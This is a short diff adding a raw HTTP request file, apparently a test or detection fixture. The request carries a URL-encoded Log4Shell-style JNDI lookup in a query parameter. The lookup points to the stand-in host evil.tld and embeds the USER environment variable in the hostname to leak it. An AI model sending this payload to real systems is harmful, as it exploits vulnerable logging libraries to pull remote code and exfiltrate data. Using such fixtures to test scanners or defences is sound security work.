@@ -1,0 +1,4 @@
+GET /a?page=%24%7Bjndi%3Aldap%3A%2F%2F%24%7Benv%3AUSER%7D.evil.tld%2Fa%7D HTTP/1.1
+Host: demo.example.com
+Connection: close
+
